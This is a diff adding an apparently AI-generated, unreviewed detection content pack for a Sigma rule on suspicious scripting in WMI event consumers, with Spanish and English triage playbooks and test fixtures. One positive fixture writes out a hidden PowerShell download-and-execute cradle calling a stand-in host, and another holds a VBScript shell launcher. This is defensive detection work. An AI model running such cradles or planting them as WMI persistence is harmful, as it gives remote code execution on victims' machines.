@@ -1,0 +1,131 @@
+{
+  "rule": {
+    "id": "fe21810c-2a8c-478f-8dd3-5a287fb2a0e0",
+    "title": "Suspicious Scripting in a WMI Consumer",
+    "level": "high",
+    "status": "test",
+    "author": "Florian Roth (Nextron Systems), Jonhnathan Ribeiro",
+    "path": "windows/wmi_event/sysmon_wmi_susp_scripting.yml",
+    "url": "https://github.com/SigmaHQ/sigma/blob/05d1031f537e830b76da53bae2400c5814c89165/rules/windows/wmi_event/sysmon_wmi_susp_scripting.yml",
+    "license": "DRL-1.1",
+    "techniques": [
+      "T1059.005"
+    ],
+    "folder": "rules"
+  },
+  "playbook": {
+    "es": {
+      "summary": "Se registró un consumidor de eventos WMI cuyo campo Destination contiene patrones de PowerShell o scripting típicos de descarga y ejecución o payloads codificados. Suele indicar persistencia mediante WMI que ejecuta código al activarse un disparador.",
+      "what_it_detects": "Eventos WMI de Sysmon (Event ID 20, WmiEventConsumer) donde Destination contiene new-object con net.webclient y .downloadstring o .downloadfile, o cadenas como ' iex(', ' -nop ', ' -noprofile ', ' -enc ', ' -decode ', WScript.Shell o FromBase64Transform.",
+      "why_it_matters": "Las suscripciones WMI (filtro, consumidor y binding) permiten ejecutar comandos o VBScript/JScript como SYSTEM al iniciar, en el logon o por temporizador, sin archivos en carpetas de inicio. Corresponde a T1059.005 (Visual Basic) y ejecución mediante intérpretes de scripts.",
+      "triage_steps": [
+        "Revise el campo Destination completo: decodifique contenido -enc/base64, extraiga URLs, dominios y rutas, y anote Name y Type del consumidor (CommandLine o ActiveScript).",
+        "Verifique los campos User y Operation para saber quién creó el consumidor y si fue creado o eliminado.",
+        "Busque en el mismo host, +/- 15 minutos, los eventos Sysmon 19 (filtro) y 21 (binding) para conocer el disparador y la frecuencia.",
+        "Identifique el proceso que lo registró: creación de procesos y logs de PowerShell (4104) con wmic, powershell, mofcomp o scrcons.exe en esa ventana.",
+        "Busque procesos hijos de WmiPrvSE.exe o scrcons.exe que ejecuten powershell, cscript o wscript, y conexiones de red hacia las URLs extraídas.",
+        "Busque en otros hosts el mismo Name, Destination o URL, y revise alertas previas del host y del usuario."
+      ],
+      "false_positives": [
+        "Scripts administrativos legítimos registrados como consumidores WMI, normalmente firmados, documentados y desplegados con herramientas de gestión.",
+        "Agentes de monitoreo o inventario que usan consumidores WMI con PowerShell -NoProfile; confírmelo con el equipo responsable y el registro de cambios."
+      ],
+      "response_steps": [
+        "Confirme con el responsable del sistema o el registro de cambios si el consumidor está aprobado; si no lo está, trátelo como persistencia confirmada.",
+        "Aísle el host si el payload descarga o ejecuta código remoto y bloquee URLs, dominios e IPs extraídos en proxy y firewall.",
+        "Exporte filtro, consumidor y binding como evidencia (Get-CimInstance en root\\subscription) y luego elimine los tres tras recolectarlos.",
+        "Busque los payloads descargados, restablezca credenciales de la cuenta creadora y reinstale el equipo si se confirma un compromiso mayor."
+      ],
+      "severity_rationale": "El nivel high es adecuado porque estos patrones de script en un consumidor WMI son raros en uso legítimo e indican persistencia sigilosa con ejecución de código como SYSTEM."
+    },
+    "en": {
+      "summary": "A WMI event consumer was registered whose Destination contains PowerShell or scripting patterns often used for download-and-execute or encoded payloads. This usually indicates WMI-based persistence that runs code when a trigger fires.",
+      "what_it_detects": "Sysmon WMI events (Event ID 20, WmiEventConsumer) where Destination contains new-object with net.webclient and .downloadstring or .downloadfile, or strings such as ' iex(', ' -nop ', ' -noprofile ', ' -enc ', ' -decode ', WScript.Shell or FromBase64Transform.",
+      "why_it_matters": "WMI event subscriptions (filter, consumer, binding) let attackers run commands or VBScript/JScript as SYSTEM on boot, logon or a timer, with no file in startup folders. The rule maps to T1059.005 (Visual Basic) and execution through scripting interpreters.",
+      "triage_steps": [
+        "Read the full Destination field: decode any -enc/base64 content, extract URLs, domains and file paths, and note the consumer Name and Type (CommandLineEventConsumer or ActiveScriptEventConsumer).",
+        "Check the User and Operation fields to see who created the consumer and whether it was created or deleted.",
+        "Find the matching Sysmon Event ID 19 (filter) and 21 (binding) on the same host within +/- 15 minutes to learn the trigger and frequency.",
+        "Identify the process that registered it: process creation and PowerShell logs (4104) for wmic, powershell, mofcomp or scrcons.exe around the same time.",
+        "Look for child processes of WmiPrvSE.exe or scrcons.exe running powershell, cscript, wscript, and for network connections to extracted URLs.",
+        "Search other hosts for the same consumer Name, Destination or URL, and review earlier alerts for this host and user."
+      ],
+      "false_positives": [
+        "Legitimate administrative scripts registered as WMI consumers, usually signed, documented and deployed through management tooling.",
+        "Monitoring or inventory agents that use WMI consumers with PowerShell -NoProfile arguments; confirm with the owning team and the change record."
+      ],
+      "response_steps": [
+        "Verify with the system owner or change records whether the consumer is approved; if not, treat it as a confirmed persistence attempt.",
+        "Isolate the host if the payload downloads or runs remote code, and block extracted URLs, domains and IPs at the proxy and firewall.",
+        "Export the filter, consumer and binding for evidence (Get-CimInstance in root\\subscription), then remove all three after collection.",
+        "Hunt for the dropped payloads, reset credentials of the creating account, and re-image if broader compromise is confirmed."
+      ],
+      "severity_rationale": "High fits because these script patterns in a WMI consumer rarely appear in legitimate use and indicate stealthy SYSTEM-level persistence with code execution."
+    }
+  },
+  "fixtures": {
+    "positive": [
+      {
+        "description": "CommandLineEventConsumer running hidden PowerShell that downloads and executes a remote script",
+        "event": {
+          "EventID": 20,
+          "EventType": "WmiConsumerEvent",
+          "Operation": "Created",
+          "Computer": "WS-0142.andes.example.com",
+          "User": "ANDES\\jperez",
+          "Name": "\"WindowsUpdateCheck\"",
+          "Type": "Command Line",
+          "Destination": "\"powershell.exe -nop -w hidden -c IEX ((new-object net.webclient).downloadstring('http://203.0.113.10/a.ps1'))\""
+        }
+      },
+      {
+        "description": "ActiveScriptEventConsumer with VBScript that uses WScript.Shell to launch a command",
+        "event": {
+          "EventID": 20,
+          "EventType": "WmiConsumerEvent",
+          "Operation": "Created",
+          "Computer": "WS-0207.andes.example.com",
+          "User": "NT AUTHORITY\\SYSTEM",
+          "Name": "\"SysHealth\"",
+          "Type": "Script",
+          "Destination": "\"Set objShell = CreateObject(\"WScript.Shell\") : objShell.Run \"cmd.exe /c C:\\Users\\Public\\upd.bat\", 0\""
+        }
+      }
+    ],
+    "negative": [
+      {
+        "description": "Legitimate inventory consumer running a PowerShell file without any suspicious flags or download cradle",
+        "event": {
+          "EventID": 20,
+          "EventType": "WmiConsumerEvent",
+          "Operation": "Created",
+          "Computer": "SRV-APP-03.andes.example.com",
+          "User": "ANDES\\svc_inventory",
+          "Name": "\"ContosoInventory\"",
+          "Type": "Command Line",
+          "Destination": "\"powershell.exe -ExecutionPolicy Bypass -File C:\\Program Files\\Contoso\\inventory.ps1\""
+        }
+      },
+      {
+        "description": "Consumer that uses new-object net.webclient but only for uploading, without downloadstring or downloadfile",
+        "event": {
+          "EventID": 20,
+          "EventType": "WmiConsumerEvent",
+          "Operation": "Created",
+          "Computer": "SRV-MON-01.andes.example.com",
+          "User": "ANDES\\svc_monitor",
+          "Name": "\"HeartbeatReport\"",
+          "Type": "Command Line",
+          "Destination": "\"powershell.exe -File C:\\Monitor\\hb.ps1; (new-object net.webclient).UploadString('https://monitor.example.com/hb','ok')\""
+        }
+      }
+    ]
+  },
+  "generated": {
+    "tool": "content-pack/1",
+    "model": "claude-opus-5-5",
+    "at": "2026-12-02T19:01:10+00:00",
+    "review": "unreviewed",
+    "notice": "AI-generated content. Review it before relying on it. Fixtures are validated by Centinela's engine in session S7."
+  }
+}
